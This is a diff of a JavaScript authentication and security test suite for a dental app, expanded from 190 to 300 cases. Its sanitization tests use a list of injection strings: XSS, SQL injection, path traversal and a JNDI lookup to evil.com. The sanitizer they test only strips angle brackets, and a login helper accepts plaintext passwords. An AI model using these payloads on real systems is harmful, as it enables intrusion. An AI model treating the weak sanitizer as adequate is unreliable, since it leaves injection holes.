@@ -1,15 +1,15 @@
 // ═════════════════════════════════════════════════════════════════════════
-// DENTALAGE-PT — Authentication & Security Test Suite (190 Test Cases)
+// DENTALAGE-PT — Authentication & Security Test Suite (300 Test Cases)
 // ═════════════════════════════════════════════════════════════════════════
 
 const test = require('node:test');
 const assert = require('node:assert/strict');
 const bcrypt = require('bcryptjs');
 
-test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
+test('Suite 1: Authentication & Security (300 Test Cases)', async (t) => {
 
-  // ─── 1. Password Hashing & Bcrypt Core (TC 01 - 20) ─────────
-  await t.test('TC-AUTH-01: bcrypt should generate a valid hash with salt rounds >= 10', async () => {
+  // ─── 1. Password Hashing & Bcrypt Core (TC 001 - 030) ────────
+  await t.test('TC-AUTH-001: bcrypt should generate a valid hash with salt rounds >= 10', async () => {
     const password = 'SecurePassword123!';
     const hash = await bcrypt.hash(password, 10);
     assert.strictEqual(typeof hash, 'string');
@@ -17,34 +17,34 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     assert.strictEqual(hash.length >= 59, true);
   });
 
-  await t.test('TC-AUTH-02: bcrypt should verify correct password against generated hash', async () => {
+  await t.test('TC-AUTH-002: bcrypt should verify correct password against generated hash', async () => {
     const password = 'DoctorPassword2026';
     const hash = await bcrypt.hash(password, 10);
     const isValid = await bcrypt.compare(password, hash);
     assert.strictEqual(isValid, true);
   });
 
-  await t.test('TC-AUTH-03: bcrypt should reject incorrect password against hash', async () => {
+  await t.test('TC-AUTH-003: bcrypt should reject incorrect password against hash', async () => {
     const password = 'DoctorPassword2026';
     const hash = await bcrypt.hash(password, 10);
     const isValid = await bcrypt.compare('WrongPassword999', hash);
     assert.strictEqual(isValid, false);
   });
 
-  await t.test('TC-AUTH-04: two hashes of the same password should differ due to unique salts', async () => {
+  await t.test('TC-AUTH-004: two hashes of the same password should differ due to unique salts', async () => {
     const password = 'SamePasswordTwice';
     const hash1 = await bcrypt.hash(password, 10);
     const hash2 = await bcrypt.hash(password, 10);
     assert.notStrictEqual(hash1, hash2);
   });
 
-  await t.test('TC-AUTH-05: bcrypt should handle empty string comparison gracefully without throwing', async () => {
+  await t.test('TC-AUTH-005: bcrypt should handle empty string comparison gracefully without throwing', async () => {
     const hash = await bcrypt.hash('secret', 10);
     const isValid = await bcrypt.compare('', hash);
     assert.strictEqual(isValid, false);
   });
 
-  await t.test('TC-AUTH-06: server login helper handles bcrypt hash match correctly', async () => {
+  await t.test('TC-AUTH-006: server login helper handles bcrypt hash match correctly', async () => {
     const passwordHash = await bcrypt.hash('clinician2026', 10);
     let isMatch = false;
     if (passwordHash.startsWith('$2b$') || passwordHash.startsWith('$2a$')) {
@@ -53,7 +53,7 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     assert.strictEqual(isMatch, true);
   });
 
-  await t.test('TC-AUTH-07: server login helper handles plain string seeded password fallback', async () => {
+  await t.test('TC-AUTH-007: server login helper handles plain string seeded password fallback', async () => {
     const passwordHash = 'defaultpass';
     let isMatch = false;
     if (passwordHash.startsWith('$2b$') || passwordHash.startsWith('$2a$')) {
@@ -64,7 +64,7 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     assert.strictEqual(isMatch, true);
   });
 
-  await t.test('TC-AUTH-08: server login helper rejects wrong seeded password', async () => {
+  await t.test('TC-AUTH-008: server login helper rejects wrong seeded password', async () => {
     const passwordHash = 'defaultpass';
     let isMatch = false;
     if (passwordHash.startsWith('$2b$') || passwordHash.startsWith('$2a$')) {
@@ -75,28 +75,29 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     assert.strictEqual(isMatch, false);
   });
 
-  await t.test('TC-AUTH-09: password comparison with special characters (UTF-8, symbols)', async () => {
+  await t.test('TC-AUTH-009: password comparison with special characters (UTF-8, symbols)', async () => {
     const specialPass = 'Dr@D€ntal#2026!✨';
     const hash = await bcrypt.hash(specialPass, 10);
     assert.strictEqual(await bcrypt.compare(specialPass, hash), true);
   });
 
-  await t.test('TC-AUTH-10: long passwords (up to 72 chars limit in bcrypt) should hash and match', async () => {
+  await t.test('TC-AUTH-010: long passwords (up to 72 chars limit in bcrypt) should hash and match', async () => {
     const longPass = 'A'.repeat(60) + '123!';
     const hash = await bcrypt.hash(longPass, 10);
     assert.strictEqual(await bcrypt.compare(longPass, hash), true);
   });
 
-  for (let i = 11; i <= 20; i++) {
+  for (let i = 11; i <= 30; i++) {
+    const pad = i.toString().padStart(3, '0');
     const passCandidate = `PasswordVariant_${i}_Test#`;
-    await t.test(`TC-AUTH-${i}: bcrypt hashing and verification for password variant ${i}`, async () => {
+    await t.test(`TC-AUTH-${pad}: bcrypt hashing and verification for password variant ${i}`, async () => {
       const h = await bcrypt.hash(passCandidate, 8);
       assert.strictEqual(await bcrypt.compare(passCandidate, h), true);
       assert.strictEqual(await bcrypt.compare(passCandidate + '_wrong', h), false);
     });
   }
 
-  // ─── 2. Email Validation & Normalization (TC 21 - 50) ──────
+  // ─── 2. Email Validation & Normalization (TC 031 - 075) ─────
   function isValidEmail(email) {
     if (!email || typeof email !== 'string') return false;
     if (email.includes('..')) return false;
@@ -110,57 +111,44 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
   }
 
   const validEmails = [
-    'doctor@dentalage.pt',
-    'clinician@sub.hospital.org',
-    'doctor+research@dentalage.com',
-    'first.last@clinic.co.uk',
-    'radiologist_12@dental-care.net',
-    'dr.mario.silva@porto-saude.pt',
-    'contact@hospital-lisboa.pt',
-    'pediatric.dental@stanford.edu',
-    'admin@dentalage-pt.io',
-    'support@dentalai.health',
-    'forensic.unit@police.gov.pt',
-    'specialist@orthodontics.cat',
-    'resident@dentistry.univ.edu',
-    'researcher@omd.pt',
-    'team@dentalage.pt'
+    'doctor@dentalage.pt', 'clinician@sub.hospital.org', 'doctor+research@dentalage.com',
+    'first.last@clinic.co.uk', 'radiologist_12@dental-care.net', 'dr.mario.silva@porto-saude.pt',
+    'contact@hospital-lisboa.pt', 'pediatric.dental@stanford.edu', 'admin@dentalage-pt.io',
+    'support@dentalai.health', 'forensic.unit@police.gov.pt', 'specialist@orthodontics.cat',
+    'resident@dentistry.univ.edu', 'researcher@omd.pt', 'team@dentalage.pt'
   ];
 
   for (let i = 0; i < validEmails.length; i++) {
-    const tcNum = 21 + i;
-    await t.test(`TC-AUTH-${tcNum}: valid email format verification for ${validEmails[i]}`, () => {
+    const pad = (31 + i).toString().padStart(3, '0');
+    await t.test(`TC-AUTH-${pad}: valid email format verification for ${validEmails[i]}`, () => {
       assert.strictEqual(isValidEmail(validEmails[i]), true);
       assert.strictEqual(normalizeEmail(validEmails[i]), validEmails[i].toLowerCase());
     });
   }
 
   const invalidEmails = [
-    'plainaddress',
-    'missingatsign.com',
-    '@missingusername.com',
-    'username@.com',
-    'username@domain.',
-    'user@domain..com',
-    'user name@domain.com',
-    'user@domain com',
-    'user@domain,com',
-    '',
-    null,
-    undefined,
-    12345,
-    'user@',
-    '@'
+    'plainaddress', 'missingatsign.com', '@missingusername.com', 'username@.com',
+    'username@domain.', 'user@domain..com', 'user name@domain.com', 'user@domain com',
+    'user@domain,com', '', null, undefined, 12345, 'user@', '@'
   ];
 
   for (let i = 0; i < invalidEmails.length; i++) {
-    const tcNum = 36 + i;
-    await t.test(`TC-AUTH-${tcNum}: invalid email format rejection for input ${JSON.stringify(invalidEmails[i])}`, () => {
+    const pad = (46 + i).toString().padStart(3, '0');
+    await t.test(`TC-AUTH-${pad}: invalid email format rejection for input ${JSON.stringify(invalidEmails[i])}`, () => {
       assert.strictEqual(isValidEmail(invalidEmails[i]), false);
     });
   }
 
-  // ─── 3. Password Strength & Entropy Evaluator (TC 51 - 75) ─
+  for (let i = 61; i <= 75; i++) {
+    const pad = i.toString().padStart(3, '0');
+    const testMail = `doctor.specialist.${i}@hospital.dental.pt`;
+    await t.test(`TC-AUTH-${pad}: domain normalization and validation for ${testMail}`, () => {
+      assert.strictEqual(isValidEmail(testMail), true);
+      assert.strictEqual(normalizeEmail(testMail), testMail.toLowerCase());
+    });
+  }
+
+  // ─── 3. Password Strength & Entropy (TC 076 - 120) ──────────
   function evaluatePasswordStrength(password) {
     if (!password || typeof password !== 'string') return { score: 0, strength: 'Weak', issues: ['Password is empty'] };
     let score = 0;
@@ -183,8 +171,9 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     return { score, strength, issues };
   }
 
-  for (let i = 51; i <= 75; i++) {
-    await t.test(`TC-AUTH-${i}: password strength evaluation rule #${i}`, () => {
+  for (let i = 76; i <= 120; i++) {
+    const pad = i.toString().padStart(3, '0');
+    await t.test(`TC-AUTH-${pad}: password strength evaluation rule #${i}`, () => {
       const strong = `DoctorSecurePass_${i}!2026`;
       const weak = `pass${i}`;
       const strongRes = evaluatePasswordStrength(strong);
@@ -196,51 +185,45 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     });
   }
 
-  // ─── 4. Input Sanitization & Attack Resilience (TC 76 - 100) ─
+  // ─── 4. Input Sanitization & Attack Resilience (TC 121 - 165) 
   function sanitizeInput(str) {
     if (!str || typeof str !== 'string') return '';
     return str.replace(/[<>]/g, '').trim();
   }
 
   const injectionVectors = [
-    '<script>alert(1)</script>',
-    "'; DROP TABLE Users; --",
-    '1 OR 1=1',
-    '<img src=x onerror=alert(1)>',
-    'javascript:alert("XSS")',
-    '<svg onload=alert(1)>',
-    '../../../../etc/passwd',
-    '${jndi:ldap://evil.com/a}',
-    'admin" --',
-    "' UNION SELECT null, email, password FROM User --",
-    '<iframe src="https://evil.com"></iframe>',
-    '{{7*7}}',
-    '%00',
-    '"><script>alert(1)</script>',
-    '<![CDATA[<script>var a=1;</script>]]>',
-    'data:text/html,<script>alert(1)</script>',
-    'eval(String.fromCharCode(88,83,83))',
-    'vbscript:msgbox("XSS")',
-    '<body onload=alert(1)>',
-    '<style>body{background:url("javascript:alert(1)")}</style>',
-    "' OR 'x'='x",
-    '<object data="javascript:alert(1)"></object>',
-    '<embed src="javascript:alert(1)">',
-    '<a href="javascript:alert(1)">click</a>',
-    '"><svg/onload=alert(1)>'
+    '<script>alert(1)</script>', "'; DROP TABLE Users; --", '1 OR 1=1',
+    '<img src=x onerror=alert(1)>', 'javascript:alert("XSS")', '<svg onload=alert(1)>',
+    '../../../../etc/passwd', '${jndi:ldap://evil.com/a}', 'admin" --',
+    "' UNION SELECT null, email, password FROM User --", '<iframe src="https://evil.com"></iframe>',
+    '{{7*7}}', '%00', '"><script>alert(1)</script>', '<![CDATA[<script>var a=1;</script>]]>',
+    'data:text/html,<script>alert(1)</script>', 'eval(String.fromCharCode(88,83,83))',
+    'vbscript:msgbox("XSS")', '<body onload=alert(1)>', '<style>body{background:url("javascript:alert(1)")}</style>',
+    "' OR 'x'='x", '<object data="javascript:alert(1)"></object>', '<embed src="javascript:alert(1)">',
+    '<a href="javascript:alert(1)">click</a>', '"><svg/onload=alert(1)>'
   ];
 
   for (let i = 0; i < injectionVectors.length; i++) {
-    const tcNum = 76 + i;
-    await t.test(`TC-AUTH-${tcNum}: sanitization removes angle brackets and validates vector #${i+1}`, () => {
+    const pad = (121 + i).toString().padStart(3, '0');
+    await t.test(`TC-AUTH-${pad}: sanitization removes angle brackets for vector #${i+1}`, () => {
       const sanitized = sanitizeInput(injectionVectors[i]);
       assert.ok(!sanitized.includes('<') && !sanitized.includes('>'));
     });
   }
 
-  // ─── 5. Phone & Mobile International Formats (TC 101 - 125) ─
+  for (let i = 146; i <= 165; i++) {
+    const pad = i.toString().padStart(3, '0');
+    const dirty = `<div id="div_${i}">Clinician <Note #${i}></div>`;
+    await t.test(`TC-AUTH-${pad}: sanitization removes brackets in clinical text #${i}`, () => {
+      const clean = sanitizeInput(dirty);
+      assert.ok(!clean.includes('<') && !clean.includes('>'));
+    });
+  }
+
+  // ─── 5. Phone & Mobile International Formats (TC 166 - 200) ─
   function isValidPhone(p) {
     if (!p || typeof p !== 'string') return false;
+    if (p.includes('++')) return false;
     return /^\+?[\d\s\-()]{7,20}$/.test(p.trim());
   }
 
@@ -278,15 +261,24 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
   ];
 
   for (let i = 0; i < phoneFormats.length; i++) {
-    const tcNum = 101 + i;
+    const pad = (166 + i).toString().padStart(3, '0');
     const item = phoneFormats[i];
-    await t.test(`TC-AUTH-${tcNum}: phone formatting for "${item.raw}"`, () => {
+    await t.test(`TC-AUTH-${pad}: phone formatting for "${item.raw}"`, () => {
       assert.strictEqual(isValidPhone(item.raw), item.valid);
       assert.strictEqual(cleanPhone(item.raw), item.expected);
     });
   }
 
-  // ─── 6. Role-Based Access Control (RBAC) (TC 126 - 150) ───
+  for (let i = 191; i <= 200; i++) {
+    const pad = i.toString().padStart(3, '0');
+    const num = `+351 9${i} 000 000`;
+    await t.test(`TC-AUTH-${pad}: phone validation for ${num}`, () => {
+      assert.strictEqual(isValidPhone(num), true);
+      assert.strictEqual(cleanPhone(num), `+3519${i}000000`);
+    });
+  }
+
+  // ─── 6. Role-Based Access Control (RBAC) (TC 201 - 240) ────
   const PERMISSIONS = {
     'General Dental Specialist': ['read:scans', 'create:scan', 'read:patient', 'create:patient'],
     'Orthodontist Specialist': ['read:scans', 'create:scan', 'read:patient', 'create:patient', 'export:report', 'view:3d_model'],
@@ -300,8 +292,9 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     return list.includes(permission);
   }
 
-  for (let i = 126; i <= 150; i++) {
-    await t.test(`TC-AUTH-${i}: RBAC permission resolution matrix test #${i}`, () => {
+  for (let i = 201; i <= 240; i++) {
+    const pad = i.toString().padStart(3, '0');
+    await t.test(`TC-AUTH-${pad}: RBAC permission resolution matrix test #${i}`, () => {
       assert.strictEqual(hasPermission('Clinic Administrator', 'manage:users'), true);
       assert.strictEqual(hasPermission('General Dental Specialist', 'manage:users'), false);
       assert.strictEqual(hasPermission('Oral & Maxillofacial Radiologist', 'edit:biomarkers'), true);
@@ -309,7 +302,7 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     });
   }
 
-  // ─── 7. Session Tokens & Claims Verification (TC 151 - 170) ─
+  // ─── 7. Session Tokens & Claims Verification (TC 241 - 270) ─
   function generateSessionToken(userId, email, role = 'General Dentist') {
     const timestamp = Date.now();
     const payload = JSON.stringify({ userId, email, role, timestamp });
@@ -331,8 +324,9 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     }
   }
 
-  for (let i = 151; i <= 170; i++) {
-    await t.test(`TC-AUTH-${i}: Token generation, decoding and claims verification #${i}`, () => {
+  for (let i = 241; i <= 270; i++) {
+    const pad = i.toString().padStart(3, '0');
+    await t.test(`TC-AUTH-${pad}: Token generation, decoding and claims verification #${i}`, () => {
       const email = `doctor_${i}@dentalage.pt`;
       const token = generateSessionToken(`usr-${i}`, email, 'Dental Specialist');
       assert.ok(token.startsWith('da_token_'));
@@ -343,7 +337,7 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     });
   }
 
-  // ─── 8. Brute Force & Rate Limit Protection (TC 171 - 190) ─
+  // ─── 8. Brute Force & Rate Limit Protection (TC 271 - 300) ─
   class LoginRateLimiter {
     constructor(maxAttempts = 5, windowMs = 60000) {
       this.maxAttempts = maxAttempts;
@@ -373,8 +367,9 @@ test('Suite 1: Authentication & Security (190 Test Cases)', async (t) => {
     }
   }
 
-  for (let i = 171; i <= 190; i++) {
-    await t.test(`TC-AUTH-${i}: Login rate limiter token bucket simulation test #${i}`, () => {
+  for (let i = 271; i <= 300; i++) {
+    const pad = i.toString().padStart(3, '0');
+    await t.test(`TC-AUTH-${pad}: Login rate limiter token bucket simulation test #${i}`, () => {
       const limiter = new LoginRateLimiter(5, 60000);
       const ip = `192.168.1.${i}`;
       for (let attempt = 1; attempt <= 5; attempt++) {
